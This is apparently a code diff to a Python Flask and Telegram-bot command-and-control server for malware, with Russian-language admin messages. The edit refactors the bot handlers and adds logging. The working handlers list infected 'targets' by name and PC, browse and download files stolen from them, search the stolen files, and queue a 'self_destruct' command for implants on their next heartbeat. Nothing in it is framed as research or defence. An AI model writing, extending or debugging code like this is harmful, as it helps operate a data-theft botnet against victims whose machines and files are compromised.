@@ -13,7 +13,6 @@ ADMIN_ID = int(os.environ.get("ADMIN_ID", "0"))
 DB_PATH = os.environ.get("DB_PATH", "/tmp/c2.db")
 UPLOAD_DIR = os.environ.get("UPLOAD_DIR", "/tmp/received_files")
 PORT = int(os.environ.get("PORT", 10000))
-# URL сервиса на Render (для webhook)
 RENDER_URL = os.environ.get("RENDER_EXTERNAL_URL", "https://dfdsfsdfs.onrender.com")
 
 logging.basicConfig(
@@ -26,7 +25,12 @@ os.makedirs(UPLOAD_DIR, exist_ok=True)
 os.makedirs(os.path.dirname(DB_PATH), exist_ok=True)
 
 app = Flask(__name__)
-bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML") if BOT_TOKEN else None
+
+if not BOT_TOKEN:
+    log.error("CRITICAL: BOT_TOKEN is missing!")
+    bot = None
+else:
+    bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML")
 
 # --- SQLITE ---
 def db():
@@ -119,8 +123,10 @@ def check_admin(message):
     if not bot:
         return False
     if message.from_user.id != ADMIN_ID:
+        log.warning(f"Access denied for {message.from_user.id}, expected {ADMIN_ID}")
         bot.reply_to(message, "⛔ Доступ запрещен.")
         return False
+    log.info(f"Access granted for {message.from_user.id}")
     return True
 
 def _user_list():
@@ -129,115 +135,119 @@ def _user_list():
             "SELECT user_id, name, pc, files_count, last_seen FROM users ORDER BY last_seen DESC"
         ).fetchall()
 
-@bot.message_handler(commands=["start"]) if bot else (lambda f: f)
-def start(message):
-    if not check_admin(message):
-        return
-    bot.reply_to(message,
-        "🟢 [Ядро] :: Админ-панель активна.\n"
-        "/infouser — список\n"
-        "/sys <id> — файлы\n"
-        "/deletuser <id> — self_destruct\n"
-        "/getfile <id> <имя> — выгрузить файл")
-
-@bot.message_handler(commands=["infouser"]) if bot else (lambda f: f)
-def info_user(message):
-    if not check_admin(message):
-        return
-    rows = _user_list()
-    if not rows:
-        bot.reply_to(message, "База пуста.")
-        return
-    text = "📊 <b>Цели:</b>\n\n"
-    for r in rows:
-        text += (f"🆔 <code>{r['user_id']}</code>\n"
-                 f"👤 {r['name']} | 💻 {r['pc']}\n"
-                 f"📁 {r['files_count']} | 🕒 {r['last_seen']}\n\n")
-    bot.send_message(message.chat.id, text)
-
-@bot.message_handler(commands=["sys"]) if bot else (lambda f: f)
-def sys_info(message):
-    if not check_admin(message):
-        return
-    args = message.text.split(maxsplit=1)
-    if len(args) < 2:
-        bot.reply_to(message, "Использование: /sys <id>")
-        return
-    uid = args[1].strip()
-    with db() as c:
-        rows = c.execute(
-            "SELECT name, type, ts FROM files WHERE user_id=? ORDER BY ts DESC LIMIT 50",
-            (uid,),
-        ).fetchall()
-    if not rows:
-        bot.reply_to(message, "Файлов нет.")
-        return
-    text = f"📂 <b>{uid}</b>\n\n"
-    for r in rows:
-        text += f"▪️ [{r['type']}] {r['name']}\n"
-    bot.send_message(message.chat.id, text)
-
-@bot.message_handler(commands=["deletuser"]) if bot else (lambda f: f)
-def delete_user(message):
-    if not check_admin(message):
-        return
-    args = message.text.split(maxsplit=1)
-    if len(args) < 2:
-        bot.reply_to(message, "Использование: /deletuser <id>")
-        return
-    uid = args[1].strip()
-    with db() as c:
-        exists = c.execute("SELECT 1 FROM users WHERE user_id=?", (uid,)).fetchone()
-        if not exists:
-            bot.reply_to(message, "Юзер не найден.")
+if bot:
+    @bot.message_handler(commands=["start"])
+    def start(message):
+        if not check_admin(message):
             return
-        c.execute("INSERT INTO commands(user_id, command, ts, delivered) VALUES(?,?,?,0)",
-                  (uid, "self_destruct", now()))
-        c.execute("UPDATE users SET files_count=0 WHERE user_id=?", (uid,))
-        c.execute("DELETE FROM files WHERE user_id=?", (uid,))
-    bot.reply_to(message, f"💀 self_destruct в очереди для {uid}. Сработает при следующем heartbeat.")
+        bot.reply_to(message,
+            "🟢 [Ядро] :: Админ-панель активна.\n"
+            "/infouser — список\n"
+            "/sys <id> — файлы\n"
+            "/deletuser <id> — self_destruct\n"
+            "/getfile <id> <имя> — выгрузить файл")
 
-@bot.message_handler(commands=["getfile"]) if bot else (lambda f: f)
-def get_file(message):
-    if not check_admin(message):
-        return
-    parts = message.text.split(maxsplit=2)
-    if len(parts) < 3:
-        bot.reply_to(message, "Использование: /getfile <id> <имя>")
-        return
-    uid, name = parts[1].strip(), parts[2].strip()
-    with db() as c:
-        row = c.execute(
-            "SELECT path FROM files WHERE user_id=? AND name LIKE ? ORDER BY ts DESC LIMIT 1",
-            (uid, f"%{name}%"),
-        ).fetchone()
-    if not row or not os.path.exists(row["path"]):
-        bot.reply_to(message, "Файл не найден на диске.")
-        return
-    with open(row["path"], "rb") as fh:
-        bot.send_document(message.chat.id, fh)
+    @bot.message_handler(commands=["infouser"])
+    def info_user(message):
+        if not check_admin(message):
+            return
+        rows = _user_list()
+        if not rows:
+            bot.reply_to(message, "База пуста.")
+            return
+        text = "📊 <b>Цели:</b>\n\n"
+        for r in rows:
+            text += (f"🆔 <code>{r['user_id']}</code>\n"
+                     f"👤 {r['name']} | 💻 {r['pc']}\n"
+                     f"📁 {r['files_count']} | 🕒 {r['last_seen']}\n\n")
+        bot.send_message(message.chat.id, text)
 
-@bot.message_handler(content_types=["text"]) if bot else (lambda f: f)
-def search(message):
-    if not check_admin(message):
-        return
-    q = message.text.lower().strip()
-    if q.startswith("/"):
-        return
-    with db() as c:
-        rows = c.execute(
-            "SELECT user_id, name, type FROM files WHERE lower(name) LIKE ? OR lower(type) LIKE ? LIMIT 20",
-            (f"%{q}%", f"%{q}%"),
-        ).fetchall()
-    if not rows:
-        bot.reply_to(message, "Ничего не найдено.")
-        return
-    bot.reply_to(message, "🔍 <b>Результаты:</b>\n" +
-                 "\n".join(f"{r['user_id']}: [{r['type']}] {r['name']}" for r in rows))
+    @bot.message_handler(commands=["sys"])
+    def sys_info(message):
+        if not check_admin(message):
+            return
+        args = message.text.split(maxsplit=1)
+        if len(args) < 2:
+            bot.reply_to(message, "Использование: /sys <id>")
+            return
+        uid = args[1].strip()
+        with db() as c:
+            rows = c.execute(
+                "SELECT name, type, ts FROM files WHERE user_id=? ORDER BY ts DESC LIMIT 50",
+                (uid,),
+            ).fetchall()
+        if not rows:
+            bot.reply_to(message, "Файлов нет.")
+            return
+        text = f"📂 <b>{uid}</b>\n\n"
+        for r in rows:
+            text += f"▪️ [{r['type']}] {r['name']}\n"
+        bot.send_message(message.chat.id, text)
+
+    @bot.message_handler(commands=["deletuser"])
+    def delete_user(message):
+        if not check_admin(message):
+            return
+        args = message.text.split(maxsplit=1)
+        if len(args) < 2:
+            bot.reply_to(message, "Использование: /deletuser <id>")
+            return
+        uid = args[1].strip()
+        with db() as c:
+            exists = c.execute("SELECT 1 FROM users WHERE user_id=?", (uid,)).fetchone()
+            if not exists:
+                bot.reply_to(message, "Юзер не найден.")
+                return
+            c.execute("INSERT INTO commands(user_id, command, ts, delivered) VALUES(?,?,?,0)",
+                      (uid, "self_destruct", now()))
+            c.execute("UPDATE users SET files_count=0 WHERE user_id=?", (uid,))
+            c.execute("DELETE FROM files WHERE user_id=?", (uid,))
+        bot.reply_to(message, f"💀 self_destruct в очереди для {uid}. Сработает при следующем heartbeat.")
+
+    @bot.message_handler(commands=["getfile"])
+    def get_file(message):
+        if not check_admin(message):
+            return
+        parts = message.text.split(maxsplit=2)
+        if len(parts) < 3:
+            bot.reply_to(message, "Использование: /getfile <id> <имя>")
+            return
+        uid, name = parts[1].strip(), parts[2].strip()
+        with db() as c:
+            row = c.execute(
+                "SELECT path FROM files WHERE user_id=? AND name LIKE ? ORDER BY ts DESC LIMIT 1",
+                (uid, f"%{name}%"),
+            ).fetchone()
+        if not row or not os.path.exists(row["path"]):
+            bot.reply_to(message, "Файл не найден на диске.")
+            return
+        with open(row["path"], "rb") as fh:
+            bot.send_document(message.chat.id, fh)
+
+    @bot.message_handler(content_types=["text"])
+    def search(message):
+        if not check_admin(message):
+            return
+        q = message.text.lower().strip()
+        if q.startswith("/"):
+            return
+        with db() as c:
+            rows = c.execute(
+                "SELECT user_id, name, type FROM files WHERE lower(name) LIKE ? OR lower(type) LIKE ? LIMIT 20",
+                (f"%{q}%", f"%{q}%"),
+            ).fetchall()
+        if not rows:
+            bot.reply_to(message, "Ничего не найдено.")
+            return
+        bot.reply_to(message, "🔍 <b>Результаты:</b>\n" +
+                     "\n".join(f"{r['user_id']}: [{r['type']}] {r['name']}" for r in rows))
+
 
 # --- WEBHOOK ---
 @app.route(f"/webhook/{BOT_TOKEN}", methods=["POST"])
 def webhook():
+    if not bot:
+        return "Bot disabled", 503
     if request.headers.get("content-type") == "application/json":
         json_string = request.get_data().decode("utf-8")
         update = telebot.types.Update.de_json(json_string)
@@ -250,7 +260,6 @@ def index():
     return "C2 is running", 200
 
 if __name__ == "__main__":
-    # Устанавливаем webhook при старте
     if bot and BOT_TOKEN:
         try:
             bot.remove_webhook()
